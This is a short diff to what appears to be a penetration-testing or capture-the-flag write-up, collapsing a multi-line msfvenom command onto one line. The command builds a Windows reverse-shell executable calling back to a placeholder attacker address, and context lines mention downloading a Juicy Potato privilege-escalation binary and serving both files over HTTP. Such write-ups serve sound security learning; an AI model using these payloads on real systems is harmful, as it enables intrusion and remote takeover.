@@ -175,10 +175,7 @@ wget https://github.com/ivanitlearning/Juicy-Potato-x86/releases/download/1.2/Ju
 I generated a 32-bit Windows reverse-shell executable with `msfvenom`:
 
 ```bash
-msfvenom -a x86 --platform windows \
-  -p windows/shell_reverse_tcp \
-  LHOST=<ATTACKER_IP> LPORT=9001 \
-  -f exe -o shell.exe
+msfvenom -a x86 --platform windows -p windows/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=9001 -f exe -o shell.exe
 ```
 
 I started a simple HTTP server in the directory containing `potato.exe` and `shell.exe`:
